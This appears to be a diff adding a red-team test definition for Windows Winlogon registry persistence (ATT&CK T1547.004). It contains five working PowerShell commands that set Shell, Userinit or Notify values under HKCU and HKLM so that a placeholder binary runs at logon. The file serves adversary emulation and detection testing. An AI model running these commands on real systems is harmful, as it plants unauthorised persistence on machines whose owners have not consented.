@@ -1,0 +1,37 @@
+{
+  "ID": "T1547.004",
+  "Title": "Boot or Logon Autostart Execution: Winlogon Helper DLL",
+  "Description": "This technique covers persistence achieved by modifying Winlogon registry keys (such as Shell, Userinit, and Notify) so that adversary-specified binaries or DLLs are automatically executed during user logon or logoff.",
+  "atomic_tests": [
+    {
+      "title": "Winlogon Shell Key Persistence - PowerShell",
+      "auto_generated_guid": "bf9f9d65-ee4d-4c3e-a843-777d04f19c38",
+      "description": "Sets the HKCU Winlogon Shell registry value to launch a specified binary alongside explorer.exe at logon.",
+      "command": "Set-ItemProperty \"HKCU:\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\\\" \"Shell\" \"explorer.exe, #{binary_to_execute}\" -Force\n"
+    },
+    {
+      "title": "Winlogon Userinit Key Persistence - PowerShell",
+      "auto_generated_guid": "fb32c935-ee2e-454b-8fa3-1c46b42e8dfb",
+      "description": "Sets the HKCU Winlogon Userinit registry value to launch a specified binary alongside userinit.exe at logon.",
+      "command": "Set-ItemProperty \"HKCU:\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\\\" \"Userinit\" \"Userinit.exe, #{binary_to_execute}\" -Force\n"
+    },
+    {
+      "title": "Winlogon Notify Key Logon Persistence - PowerShell",
+      "auto_generated_guid": "d40da266-e073-4e5a-bb8b-2b385023e5f9",
+      "description": "Creates a Winlogon Notify subkey configured to load a notification package DLL and invoke a specified function at logon.",
+      "command": "New-Item \"HKCU:\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\\Notify\\AtomicRedTeam\" -Force\nSet-ItemProperty \"HKCU:\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\\Notify\\AtomicRedTeam\" \"DllName\" \"#{binary_to_execute}\" -Type ExpandString -Force\nSet-ItemProperty \"HKCU:\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\\Notify\\AtomicRedTeam\" \"Logon\" \"#{function_to_execute}\" -Force\nSet-ItemProperty \"HKCU:\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\\Notify\\AtomicRedTeam\" \"Impersonate\" 1 -Type DWord -Force\nSet-ItemProperty \"HKCU:\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\\Notify\\AtomicRedTeam\" \"Asynchronous\" 0 -Type DWord -Force\n"
+    },
+    {
+      "title": "Winlogon HKLM Shell Key Persistence - PowerShell",
+      "auto_generated_guid": "95a3c42f-8c88-4952-ad60-13b81d929a9d",
+      "description": "Sets the HKLM Winlogon Shell registry value to launch a specified binary alongside explorer.exe at logon for all users.",
+      "command": "Set-ItemProperty \"HKLM:\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\\\" \"Shell\" \"explorer.exe, #{binary_to_execute}\" -Force\n"
+    },
+    {
+      "title": "Winlogon HKLM Userinit Key Persistence - PowerShell",
+      "auto_generated_guid": "f9b8daff-8fa7-4e6a-a1a7-7c14675a545b",
+      "description": "Sets the HKLM Winlogon Userinit registry value to launch a specified binary alongside userinit.exe at logon for all users.",
+      "command": "Set-ItemProperty \"HKLM:\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\\\" \"Userinit\" \"Userinit.exe, #{binary_to_execute}\" -Force\n"
+    }
+  ]
+}
